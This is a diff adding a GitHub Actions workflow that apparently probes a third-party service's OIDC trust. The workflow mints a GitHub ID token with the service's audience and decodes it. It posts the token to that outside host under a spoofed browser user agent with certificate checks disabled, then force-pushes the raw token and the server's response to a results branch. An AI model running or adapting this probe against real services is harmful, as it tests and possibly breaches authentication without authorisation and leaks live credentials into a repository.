@@ -1,0 +1,52 @@
+name: i39630-oidc
+on:
+  push:
+    branches:
+      - i39630-probe
+permissions:
+  contents: write
+  id-token: write
+jobs:
+  mint:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          fetch-depth: 1
+      - name: mint-and-submit
+        shell: bash
+        env:
+          UA: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36"
+        run: |
+          set -u
+          mkdir -p out
+          echo "RUN=$GITHUB_RUN_ID SHA=$GITHUB_SHA REF=$GITHUB_REF REPO=$GITHUB_REPOSITORY"
+          python3 - <<'PY'
+          import json, os, subprocess, urllib.parse, base64
+          ua = os.environ['UA']
+          url = os.environ['ACTIONS_ID_TOKEN_REQUEST_URL']
+          rtok = os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN']
+          aud = 'https://developer.botim.me/console/api/p/git-webhook'
+          u = url + '&audience=' + urllib.parse.quote(aud, safe='')
+          r = subprocess.run(['curl','-sS','-m','15','-H','Authorization: bearer ' + rtok, u], capture_output=True, text=True)
+          tok = json.loads(r.stdout)['value']
+          open('out/tok.txt','w').write(tok)
+          hdr = tok.split('.')[0]; hdr += '=' * (-len(hdr) % 4)
+          body = tok.split('.')[1]; body += '=' * (-len(body) % 4)
+          hd = json.loads(base64.urlsafe_b64decode(hdr))
+          pl = json.loads(base64.urlsafe_b64decode(body))
+          p = subprocess.run(['curl','-sk','-m','20','-X','POST','-H','User-Agent: ' + ua,
+                              '-H','Accept: */*','-F','oidc_jwt=<out/tok.txt',
+                              '-w','\n[%{http_code} %{size_download} %{time_total}]',
+                              'https://developer.botim.me/console/api/p/git-webhook'], capture_output=True, text=True)
+          out = 'REPO=%s\nHEAD=%s\nPAYLOAD=%s\nRESP=%s\nERR=%s\n' % (
+              os.environ['GITHUB_REPOSITORY'], json.dumps(hd), json.dumps(pl), p.stdout, p.stderr)
+          open('out/result.txt','w').write(out)
+          print(out)
+          PY
+          git config user.email "oidc-bot@example.com"
+          git config user.name "oidc-bot"
+          git checkout -B i39630-results
+          git add -A
+          git commit -m "i39630 oidc probe results" || true
+          git push -f origin HEAD:i39630-results
